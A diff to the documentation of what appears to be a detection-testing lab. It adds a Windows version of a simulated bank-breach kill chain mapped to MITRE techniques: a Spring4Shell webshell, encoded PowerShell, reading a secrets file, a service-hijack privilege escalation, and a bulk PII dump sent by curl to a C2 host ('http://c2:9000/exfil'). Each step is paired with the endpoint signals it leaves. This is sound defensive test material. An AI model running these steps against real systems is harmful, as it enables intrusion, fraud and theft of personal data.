@@ -21,6 +21,26 @@ attacker in the external segment) · 🛡️ **your security stack** (endpoint/r
 | 7 | Collection | **T1005** | Root `psql` bulk `SELECT` of the entire `customers` table (names, SSNs, emails, account numbers, balances, plaintext passwords) | **Bulk read of the crown-jewel PII table** by a newly-root process |
 | 8 | Exfiltration | **T1041** | `curl` the CSV dump to `http://c2:9000/exfil` (external segment) | **Outbound data transfer from the web tier to an external host** — cross-segment egress of PII |
 
+## Windows target (deploy/vm-windows)
+
+The **same** kill chain runs against a Windows Server bank box
+([`deploy/vm-windows/`](../deploy/vm-windows/)), selected with `TARGET_OS=windows`
+([`sirius/src/config.js`](../sirius/src/config.js)). The stages and MITRE techniques are the
+same; only the OS-native primitives (and thus the endpoint signals) differ:
+
+| # | Stage | Windows variant | Observable signal on the Windows host |
+|---|-------|-----------------|---------------------------------------|
+| 2 | Initial Access (T1190) | Same Spring4Shell POST; JSP execs via `cmd.exe` | Tomcat writes `.jsp` under `C:\tomcat\webapps\ROOT\` |
+| 3 | Execution (T1059.003) | webshell → `cmd.exe /c`; clean webshell dropped via `powershell -EncodedCommand` | Tomcat (`svc_tomcat`) spawns `cmd.exe` / encoded-command PowerShell |
+| 4 | Credential Access (T1552.001) | `type ...\application.properties` | web process reads the config/secrets file |
+| 5 | Impact (T1565.001) | `set PGPASSWORD=... && psql UPDATE ...` | DB write from the web tier draining the account |
+| 6 | Privilege Escalation (**T1543.003**) | hijack the misconfigured LocalSystem **`SiriusBackup`** service: `sc config SiriusBackup binPath= ...` + `sc start` | `svc_tomcat` → **SYSTEM**; service-config change + service start; SYSTEM process spawned |
+| 7–8 | Collection + Exfiltration (T1005, T1041) | the SYSTEM `.bat` runs `psql` bulk dump then `curl.exe` POST to the C2 | bulk PII read as SYSTEM; outbound `curl.exe` to the external C2 |
+
+On Windows the privesc is a **service hijack** (T1543.003) rather than `sudo`/SUID (T1548) —
+the misconfigured-service ACL is the planted foothold. The encoded-command PowerShell and the
+`sc config`/`sc start` pair are high-signal Windows telemetry the XDR agent should correlate.
+
 ## Why the exploit actually works here (not simulated)
 
 - **Vulnerable stack by design:** Spring MVC **5.3.17** WAR on **standalone
